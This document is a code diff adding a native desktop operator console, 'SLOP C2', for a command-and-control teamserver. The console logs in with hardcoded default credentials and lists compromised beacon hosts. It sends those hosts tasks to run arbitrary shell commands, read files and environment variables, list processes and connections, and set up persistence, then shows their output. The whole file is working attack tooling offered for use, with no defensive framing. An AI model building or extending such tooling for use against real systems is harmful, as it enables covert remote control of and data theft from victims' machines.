@@ -1,0 +1,580 @@
+// Blood native desktop UI for the C2 teamserver (talks to the web API on :8080).
+namespace c2ui
+
+@derive(std.Json)
+pub struct Beacon {
+    pub id: str,
+    pub online: bool,
+    pub hostname: str,
+    pub username: str,
+    pub os: str,
+    pub arch: str,
+    pub addr: str,
+    pub sleep_ms: u64,
+    pub jitter: u64,
+    pub pending: u64,
+    pub age_ms: u64,
+}
+
+@derive(std.Json)
+pub struct BeaconsResp { pub beacons: Vec<Beacon> }
+
+@derive(std.Json)
+pub struct EventsResp { pub events: Vec<str> }
+
+@derive(std.Json)
+pub struct LoginResp { pub ok: bool, pub token: str, pub user: str }
+
+@derive(std.Json)
+pub struct TaskResp { pub task_id: str }
+
+@derive(std.Json)
+pub struct ResultResp {
+    pub id: str,
+    pub state: u64,
+    pub status: u64,
+    pub output_b64: str,
+}
+
+struct State {
+    server: str,
+    user: str,
+    token: str,
+    beacons: Vec<Beacon>,
+    events: Vec<str>,
+    selected: u64,
+    has_sel: bool,
+    cmd: str,
+    path: str,
+    sleep_ms: str,
+    jitter: str,
+    console: Vec<str>,
+    pending_tid: str,
+    pending_label: str,
+    status: str,
+    ticking: bool,
+}
+
+enum Msg {
+    Tick,
+    Refresh,
+    PollResult,
+    Select(u64),
+    RunExec,
+    Sysinfo,
+    Ps,
+    Netstat,
+    Env,
+    Ls,
+    Cat,
+    Persist,
+    ExitBeacon,
+    Sleep,
+    Clear,
+    CmdChanged(str),
+    PathChanged(str),
+    SleepMsChanged(str),
+    JitterChanged(str),
+}
+
+fn json_escape(s: str) -> str {
+    let b = std.bytes.Bytes.with_capacity(s.len() + 16)
+    for i in 0..s.len() {
+        let c = s.byte(i)
+        if c == '"' {
+            b.push_str("\\\"")
+        } else if c == '\\' {
+            b.push_str("\\\\")
+        } else if c == '\n' {
+            b.push_str("\\n")
+        } else if c == '\r' {
+            b.push_str("\\r")
+        } else if c == '\t' {
+            b.push_str("\\t")
+        } else {
+            b.push_byte(c)
+        }
+    }
+    b.to_str() catch { _ => "" }
+}
+
+fn b64enc(data: [u8]) -> str {
+    std.enc.base64_str(data, std.enc.Base64.Standard)
+}
+
+fn b64dec(s: str) -> Vec<u8> {
+    if s.len() == 0 || s == "-" { return Vec.new<u8>() }
+    let bs = std.bytes.of_str(s)
+    std.enc.base64_decode_vec(bs.view_of(), std.enc.Base64.Standard) catch { _ => Vec.new<u8>() }
+}
+
+fn b64dec_text(s: str) -> str {
+    let bytes = b64dec(s)
+    std.text.from_utf8(bytes) catch { _ => "" }
+}
+
+fn net_send(raw: i32, data: [u8]) -> bool needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let res: bool = try { std.sys.Net.send(fd, data)?; true } catch { _ => false }
+    let _ = std.os.into_raw(move fd)
+    res
+}
+
+fn net_recv(raw: i32, mut buf: std.bytes.Bytes) -> bool needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let res: Option<u64> = try { .Some(std.sys.Net.recv_upto(fd, mut buf, 65536)?) } catch { _ => .None }
+    let _ = std.os.into_raw(move fd)
+    match res {
+        .Some(n) => n > 0,
+        .None => false,
+    }
+}
+
+fn close_raw(raw: i32) needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    std.sys.Net.close_quiet(move fd)
+}
+
+fn http_call(server: str, method: str, path: str, body: str) -> Option<str> needs { std.sys.Net } {
+    let addr = std.sys.SocketAddr.parse(server) catch { _ => { return .None } }
+    let fd = std.sys.Net.connect(addr, .Some(std.os.Timespec { sec: 3, nsec: 0 })) catch { _ => { return .None } }
+    let raw = std.os.into_raw(move fd)
+    let req = "$method $path HTTP/1.1\r\nHost: $server\r\nContent-Type: application/json\r\nContent-Length: ${body.len()}\r\nConnection: close\r\n\r\n$body"
+    let rb = std.bytes.of_str(req)
+    let ok = net_send(raw, rb.view_of())
+    let buf = std.bytes.Bytes.with_capacity(16384)
+    if ok {
+        loop {
+            if !net_recv(raw, mut buf) { break }
+        }
+    }
+    close_raw(raw)
+    if !ok { return .None }
+    let rawv = buf.view_of()
+    let sep = std.bytes.of_str("\r\n\r\n")
+    let he = std.bytes.find(rawv, 0, rawv.len(), sep.view_of())
+    if he >= rawv.len() { return .None }
+    let body_bytes = rawv[he + 4..rawv.len()].to_vec()
+    let out: Option<str> = try { .Some(std.text.from_utf8(body_bytes)?) } catch { _ => .None }
+    out
+}
+
+fn login(server: str, user: str, pass: str) -> Option<str> needs { std.sys.Net } {
+    let body = "{\"user\":\"${json_escape(user)}\",\"pass\":\"${json_escape(pass)}\"}"
+    let resp = http_call(server, "POST", "/api/login", body)
+    match resp {
+        .Some(s) => {
+            let r_opt: Option<LoginResp> = try { .Some(std.json.decode<LoginResp>(s)?) } catch { _ => .None }
+            match r_opt {
+                .Some(r) => .Some(r.token.clone()),
+                .None => .None,
+            }
+        },
+        .None => .None,
+    }
+}
+
+fn fetch_beacons(server: str, token: str) -> Vec<Beacon> needs { std.sys.Net } {
+    let resp = http_call(server, "GET", "/api/beacons?token=$token", "")
+    match resp {
+        .Some(s) => {
+            let r_opt: Option<BeaconsResp> = try { .Some(std.json.decode<BeaconsResp>(s)?) } catch { _ => .None }
+            match r_opt {
+                .Some(r) => r.beacons,
+                .None => Vec.new<Beacon>(),
+            }
+        },
+        .None => Vec.new<Beacon>(),
+    }
+}
+
+fn fetch_events(server: str, token: str) -> Vec<str> needs { std.sys.Net } {
+    let resp = http_call(server, "GET", "/api/events?token=$token", "")
+    match resp {
+        .Some(s) => {
+            let r_opt: Option<EventsResp> = try { .Some(std.json.decode<EventsResp>(s)?) } catch { _ => .None }
+            match r_opt {
+                .Some(r) => r.events,
+                .None => Vec.new<str>(),
+            }
+        },
+        .None => Vec.new<str>(),
+    }
+}
+
+fn submit_task(server: str, token: str, beacon: str, op: str, arg1: str, arg2: str) -> Option<str> needs { std.sys.Net } {
+    let a1 = b64enc(std.bytes.of_str(arg1).view_of())
+    let body = "{\"token\":\"$token\",\"beacon\":\"$beacon\",\"op\":\"$op\",\"arg1\":\"$a1\",\"arg2\":\"$arg2\"}"
+    let resp = http_call(server, "POST", "/api/task", body)
+    match resp {
+        .Some(s) => {
+            let r_opt: Option<TaskResp> = try { .Some(std.json.decode<TaskResp>(s)?) } catch { _ => .None }
+            match r_opt {
+                .Some(r) => .Some(r.task_id.clone()),
+                .None => .None,
+            }
+        },
+        .None => .None,
+    }
+}
+
+fn poll_result(server: str, token: str, tid: str) -> Option<ResultResp> needs { std.sys.Net } {
+    let resp = http_call(server, "GET", "/api/result?token=$token&id=$tid", "")
+    match resp {
+        .Some(s) => {
+            let r_opt: Option<ResultResp> = try { .Some(std.json.decode<ResultResp>(s)?) } catch { _ => .None }
+            r_opt
+        },
+        .None => .None,
+    }
+}
+
+fn push_console(mut console: Vec<str>, text: str) {
+    for line in text.split("\n") {
+        console.push(line.clone())
+    }
+    while console.len() > 400 {
+        let _r: Option<str> = try { .Some(console.remove(0)?) } catch { _ => .None }
+    }
+}
+
+fn start_task(mut s: State, op: str, arg1: str, arg2: str, label: str, mut cmds: ui.Cmds<Msg>) needs { std.sys.Net } {
+    if !s.has_sel || s.selected >= s.beacons.len() {
+        s.status = "select a beacon first".clone()
+        return
+    }
+    let bid = s.beacons[s.selected].id.clone()
+    let tid_opt = submit_task(s.server, s.token, bid, op, arg1, arg2)
+    match tid_opt {
+        .Some(tid) => {
+            s.pending_tid = tid.clone()
+            s.pending_label = label.clone()
+            s.status = "task #$tid running ($label)".clone()
+            push_console(mut s.console, "[task #$tid] $label")
+            cmds.after(std.time.millis(250i64), .PollResult)
+        },
+        .None => {
+            s.status = "task failed to queue".clone()
+            push_console(mut s.console, "[error] failed to queue $label")
+        },
+    }
+}
+
+fn do_refresh(mut s: State) needs { std.sys.Net } {
+    s.beacons = fetch_beacons(s.server, s.token)
+    s.events = fetch_events(s.server, s.token)
+    if s.has_sel && s.selected >= s.beacons.len() {
+        s.has_sel = false
+    }
+    if !s.has_sel && s.beacons.len() > 0 {
+        s.selected = 0
+        s.has_sel = true
+    }
+}
+
+fn draw(s: State, mut v: ui.View<Msg>) {
+    let t = ui.Theme.dark()
+    let accent = ui.Color.srgb(255u8, 77u8, 77u8, 1.0)
+    let green = ui.Color.srgb(56u8, 211u8, 159u8, 1.0)
+    let amber = ui.Color.srgb(245u8, 185u8, 66u8, 1.0)
+    let red = ui.Color.srgb(255u8, 92u8, 114u8, 1.0)
+    let muted = ui.Color.srgb(127u8, 142u8, 168u8, 1.0)
+    let panel_bg = ui.Color.from_rgb(0x151012u32, 1.0)
+    let row_bg = ui.Color.from_rgb(0x1e1417u32, 1.0)
+    let sel_bg = ui.Color.from_rgb(0x2a161au32, 1.0)
+    let border = ui.Color.from_rgb(0x3a2429u32, 1.0)
+
+    let root_st = v.style(ui.Style { bg: .Some(ui.Color.from_rgb(0x0d0a0bu32, 1.0)), pad: ui.Insets.all(14.0) })
+    let title_st = v.style(ui.Style { color: .Some(accent), font: ui.Font.sized(22.0, ui.FACE_BOLD) })
+    let sub_st = v.style(ui.Style { color: .Some(muted), font: ui.Font.sized(12.0, ui.FACE_REGULAR) })
+    let panel_st = v.style(ui.Style { bg: .Some(panel_bg), border: .Some(border), border_w: 1.0, radius: 10.0, pad: ui.Insets.all(10.0) })
+    let h2_st = v.style(ui.Style { color: .Some(muted), font: ui.Font.sized(11.0, ui.FACE_SEMIBOLD) })
+    let mono_st = v.style(ui.Style { color: .Some(ui.Color.from_rgb(0xd7e0eeu32, 1.0)), font: ui.Font.sized(12.0, ui.FACE_MONO) })
+    let host_st = v.style(ui.Style { color: .Some(ui.Color.from_rgb(0xf4f4f5u32, 1.0)), font: ui.Font.sized(13.0, ui.FACE_SEMIBOLD) })
+    let ok_st = v.style(ui.Style { color: .Some(green), font: ui.Font.sized(12.0, ui.FACE_MEDIUM) })
+    let bad_st = v.style(ui.Style { color: .Some(red), font: ui.Font.sized(12.0, ui.FACE_MEDIUM) })
+    let amber_st = v.style(ui.Style { color: .Some(amber), font: ui.Font.sized(12.0, ui.FACE_MEDIUM) })
+    let accent_st = v.style(ui.Style { color: .Some(accent), font: ui.Font.sized(12.0, ui.FACE_MEDIUM) })
+    let btn_st = v.style(ui.Style {
+        bg: .Some(row_bg),
+        border: .Some(border),
+        border_w: 1.0,
+        radius: 6.0,
+        pad: ui.Insets.xy(10.0, 6.0),
+        color: .Some(ui.Color.from_rgb(0xd7e0eeu32, 1.0)),
+        hover_bg: .Some(ui.Color.from_rgb(0x3a1c22u32, 1.0)),
+        pressed_bg: .Some(ui.Color.from_rgb(0x4d2228u32, 1.0)),
+    })
+    let run_st = v.style(ui.Style {
+        bg: .Some(ui.Color.from_rgb(0x3a1216u32, 1.0)),
+        border: .Some(ui.Color.from_rgb(0x7a2530u32, 1.0)),
+        border_w: 1.0,
+        radius: 6.0,
+        pad: ui.Insets.xy(12.0, 6.0),
+        color: .Some(ui.Color.from_rgb(0xffd0d4u32, 1.0)),
+        hover_bg: .Some(ui.Color.from_rgb(0x4d181du32, 1.0)),
+        pressed_bg: .Some(ui.Color.from_rgb(0x7a2530u32, 1.0)),
+    })
+    let danger_st = v.style(ui.Style {
+        bg: .Some(row_bg),
+        border: .Some(ui.Color.from_rgb(0x5c2730u32, 1.0)),
+        border_w: 1.0,
+        radius: 6.0,
+        pad: ui.Insets.xy(10.0, 6.0),
+        color: .Some(ui.Color.from_rgb(0xff9aa8u32, 1.0)),
+        hover_bg: .Some(ui.Color.from_rgb(0x3a1c22u32, 1.0)),
+    })
+
+    v.col("root", ui.Box { h: .Fill, gap: 10.0, style: root_st }) { mut v =>
+        // header
+        v.row("header", ui.Box { gap: 12.0, align: .Center }) { mut v =>
+            v.text("title", "SLOP C2", title_st)
+            v.label_styled("native operator console", sub_st)
+            v.space()
+            let conn_st = if s.token.len() > 0 { ok_st } else { bad_st }
+            v.label_styled(if s.token.len() > 0 { "● live" } else { "○ offline" }, conn_st)
+            v.label_styled("${s.user}", accent_st)
+            v.button_styled("refresh", "Refresh", btn_st, .Refresh)
+        }
+
+        v.row("main", ui.Box { h: .Fill, gap: 10.0 }) { mut v =>
+            // sidebar
+            v.col("side", ui.Box { w: .Fixed(520.0), h: .Fill, gap: 6.0, style: panel_st }) { mut v =>
+                v.row("bhead", ui.Box { gap: 6.0 }) { mut v =>
+                    v.label_styled("BEACONS", h2_st)
+                    v.label_styled("${s.beacons.len()}", sub_st)
+                }
+                v.scroll("blist", ui.Box { h: .Fill, gap: 4.0 }) { mut v =>
+                    if s.beacons.len() == 0 {
+                        v.label_styled("no beacons online", sub_st)
+                    }
+                    for i in 0..s.beacons.len() {
+                        let b = s.beacons[i]
+                        let is_sel = s.has_sel && s.selected == i
+                        let rbg = if is_sel { sel_bg } else { row_bg }
+                        let rst = v.style(ui.Style {
+                            bg: .Some(rbg),
+                            hover_bg: .Some(ui.Color.from_rgb(0x3a1c22u32, 1.0)),
+                            radius: 6.0,
+                            pad: ui.Insets.xy(8.0, 6.0),
+                        })
+                        v.row_ix(i, ui.Box { gap: 8.0, align: .Center, style: rst }) { mut v =>
+                            v.on_click(.Select(i))
+                            v.label_styled(if b.online { "●" } else { "○" }, if b.online { ok_st } else { sub_st })
+                            v.col_ix(0, ui.Box { gap: 1.0 }) { mut v =>
+                                v.label_styled("${b.hostname}", host_st)
+                                v.label_styled("${b.username} · ${b.os}/${b.arch}", sub_st)
+                            }
+                            v.space()
+                            v.col_ix(1, ui.Box { gap: 1.0 }) { mut v =>
+                                v.label_styled(if b.online { "online" } else { "offline" }, if b.online { ok_st } else { bad_st })
+                                v.label_styled("${b.addr}", mono_st)
+                                v.label_styled("${b.sleep_ms}ms · pending ${b.pending}", sub_st)
+                            }
+                        }
+                    }
+                }
+            }
+
+            // session panel
+            v.col("sess", ui.Box { w: .Fill, h: .Fill, gap: 8.0, style: panel_st }) { mut v =>
+                if s.has_sel && s.selected < s.beacons.len() {
+                    let b = s.beacons[s.selected]
+                    v.row("shead", ui.Box { gap: 8.0, align: .Center }) { mut v =>
+                        v.text("sname", "${b.hostname}", title_st)
+                        v.label_styled("${b.username} · ${b.os}/${b.arch} · ${b.addr}", sub_st)
+                        v.space()
+                        v.label_styled("sleep ${b.sleep_ms}ms · jitter ${b.jitter}%", amber_st)
+                    }
+                    v.label_styled("${b.id}", sub_st)
+
+                    v.row("actions", ui.Box { gap: 6.0 }) { mut v =>
+                        v.button_styled("sysinfo", "sysinfo", btn_st, .Sysinfo)
+                        v.button_styled("ps", "ps", btn_st, .Ps)
+                        v.button_styled("netstat", "netstat", btn_st, .Netstat)
+                        v.button_styled("env", "env", btn_st, .Env)
+                        v.button_styled("persist", "persist", btn_st, .Persist)
+                        v.button_styled("exitb", "exit beacon", danger_st, .ExitBeacon)
+                    }
+
+                    v.row("execrow", ui.Box { gap: 6.0, align: .Center }) { mut v =>
+                        v.label_styled("$", accent_st)
+                        v.field("cmd", "shell command (exec)...", s.cmd, ui.FieldSpec { w: .Fill, h: .Fixed { pt: 32.0 } }, { move x => .CmdChanged(x) })
+                        v.button_styled("run", "Run", run_st, .RunExec)
+                    }
+                    v.row("pathrow", ui.Box { gap: 6.0, align: .Center }) { mut v =>
+                        v.field("path", "path for ls/cat (default .)", s.path, ui.FieldSpec { w: .Fill, h: .Fixed { pt: 32.0 } }, { move x => .PathChanged(x) })
+                        v.button_styled("ls", "ls", btn_st, .Ls)
+                        v.button_styled("cat", "cat", btn_st, .Cat)
+                    }
+                    v.row("sleeprow", ui.Box { gap: 6.0, align: .Center }) { mut v =>
+                        v.label_styled("sleep ms", sub_st)
+                        v.field("sms", "5000", s.sleep_ms, ui.FieldSpec { w: .Fixed { pt: 90.0 }, h: .Fixed { pt: 32.0 } }, { move x => .SleepMsChanged(x) })
+                        v.label_styled("jitter %", sub_st)
+                        v.field("sjit", "20", s.jitter, ui.FieldSpec { w: .Fixed { pt: 70.0 }, h: .Fixed { pt: 32.0 } }, { move x => .JitterChanged(x) })
+                        v.button_styled("sleepbtn", "set sleep", btn_st, .Sleep)
+                        v.space()
+                        v.label_styled(if s.pending_tid.len() > 0 { "⏳ ${s.status}" } else { s.status }, if s.pending_tid.len() > 0 { amber_st } else { sub_st })
+                    }
+
+                    v.row("conhead", ui.Box { gap: 6.0, align: .Center }) { mut v =>
+                        v.label_styled("OUTPUT", h2_st)
+                        v.space()
+                        v.button_styled("clear", "clear", btn_st, .Clear)
+                    }
+                    v.scroll("console", ui.Box { h: .Fill, gap: 2.0, style: v.style(ui.Style { bg: .Some(ui.Color.from_rgb(0x0d090au32, 1.0)), radius: 6.0, pad: ui.Insets.all(8.0) }) }) { mut v =>
+                        for i in 0..s.console.len() {
+                            v.text("cl$i", s.console[i], mono_st)
+                        }
+                    }
+                } else {
+                    v.label_styled("Select a beacon from the list", sub_st)
+                }
+            }
+        }
+
+        // events panel
+        v.col("events", ui.Box { h: .Fixed(170.0), gap: 4.0, style: panel_st }) { mut v =>
+            v.label_styled("EVENTS  ${s.events.len()}", h2_st)
+            v.scroll("evlist", ui.Box { h: .Fill, gap: 2.0 }) { mut v =>
+                let n = s.events.len()
+                let start = if n > 30 { n - 30 } else { 0 }
+                for i in start..n {
+                    let ev = s.events[i]
+                    let est = if ev.starts_with("checkin ") { ok_st } else if ev.starts_with("offline ") { bad_st } else if ev.starts_with("task ") { accent_st } else if ev.starts_with("operator ") { amber_st } else { sub_st }
+                    v.text("ev$i", ev, est)
+                }
+            }
+        }
+    }
+}
+
+fn on(mut s: State, move msg: Msg, mut cmds: ui.Cmds<Msg>) needs { std.sys.Net } {
+    match move msg {
+        .Tick => {
+            s.ticking = true
+            do_refresh(mut s)
+            cmds.after(std.time.millis(1500i64), .Tick)
+        },
+        .Refresh => {
+            do_refresh(mut s)
+            if !s.ticking { cmds.after(std.time.millis(1500i64), .Tick) }
+        },
+        .PollResult => {
+            if s.pending_tid.len() > 0 {
+                let r_opt = poll_result(s.server, s.token, s.pending_tid)
+                match r_opt {
+                    .Some(r) => {
+                        if r.state == 2u64 {
+                            let out = b64dec_text(r.output_b64)
+                            push_console(mut s.console, "┌─ result #${s.pending_tid} · status ${r.status} · ${out.len()} B")
+                            push_console(mut s.console, out)
+                            push_console(mut s.console, "└─")
+                            s.status = "task #${s.pending_tid} done (status ${r.status})".clone()
+                            s.pending_tid = "".clone()
+                            s.pending_label = "".clone()
+                            do_refresh(mut s)
+                        } else {
+                            cmds.after(std.time.millis(300i64), .PollResult)
+                        }
+                    },
+                    .None => {
+                        cmds.after(std.time.millis(400i64), .PollResult)
+                    },
+                }
+            }
+        },
+        .Select(i) => {
+            if i < s.beacons.len() {
+                s.selected = i
+                s.has_sel = true
+            }
+            if !s.ticking { cmds.after(std.time.millis(500i64), .Tick) }
+        },
+        .CmdChanged(v) => { s.cmd = v },
+        .PathChanged(v) => { s.path = v },
+        .SleepMsChanged(v) => { s.sleep_ms = v },
+        .JitterChanged(v) => { s.jitter = v },
+        .Clear => { s.console = Vec.new<str>() },
+        .RunExec => {
+            let cmd = s.cmd.clone()
+            if cmd.len() > 0 {
+                s.cmd = "".clone()
+                start_task(mut s, "exec", cmd.clone(), "", cmd, mut cmds)
+            }
+        },
+        .Sysinfo => { start_task(mut s, "sysinfo", "", "", "sysinfo", mut cmds) },
+        .Ps => { start_task(mut s, "ps", "", "", "ps", mut cmds) },
+        .Netstat => { start_task(mut s, "netstat", "", "", "netstat", mut cmds) },
+        .Env => { start_task(mut s, "env", "", "", "env", mut cmds) },
+        .Persist => { start_task(mut s, "persist", "", "", "persist", mut cmds) },
+        .ExitBeacon => { start_task(mut s, "exit", "", "", "exit beacon", mut cmds) },
+        .Ls => {
+            let p = if s.path.len() > 0 { s.path.clone() } else { ".".clone() }
+            start_task(mut s, "ls", p.clone(), "", "ls $p", mut cmds)
+        },
+        .Cat => {
+            let p = s.path.clone()
+            start_task(mut s, "cat", p.clone(), "", "cat $p", mut cmds)
+        },
+        .Sleep => {
+            let ms = s.sleep_ms.clone()
+            let jit = s.jitter.clone()
+            start_task(mut s, "sleep", ms.clone(), jit.clone(), "sleep $ms $jit%", mut cmds)
+        },
+    }
+}
+
+fn arg_value(args: Vec<str>, name: str, fallback: str) -> str {
+    for i in 0..args.len() {
+        if args[i] == name && i + 1 < args.len() {
+            return args[i + 1].clone()
+        }
+    }
+    fallback.clone()
+}
+
+pub fn main() -> u8 {
+    provide { std.sys.Host } {
+        let args = std.os.args()
+        let server = arg_value(args, "--server", "127.0.0.1:8080")
+        let user = arg_value(args, "--user", "alpha")
+        let pass = arg_value(args, "--pass", "alphapass")
+        let token = ""
+        let beacons = Vec.new<Beacon>()
+        let events = Vec.new<str>()
+        let console = Vec.new<str>()
+        let tok_opt = login(server, user, pass)
+        match tok_opt {
+            .Some(t) => { token = t },
+            .None => {
+                push_console(mut console, "[error] login failed to $server")
+            },
+        }
+        if token.len() > 0 {
+            beacons = fetch_beacons(server, token)
+            events = fetch_events(server, token)
+        }
+        let st = State {
+            server,
+            user,
+            token,
+            beacons,
+            events,
+            selected: 0u64,
+            has_sel: beacons.len() > 0,
+            cmd: "".clone(),
+            path: ".".clone(),
+            sleep_ms: "5000".clone(),
+            jitter: "20".clone(),
+            console,
+            pending_tid: "".clone(),
+            pending_label: "".clone(),
+            status: "ready".clone(),
+            ticking: false,
+        }
+        provide { ui.WindowHost } {
+            ui.app.run("SLOP C2", 1280.0, 800.0, move st, draw, on)
+        }
+    }
+}
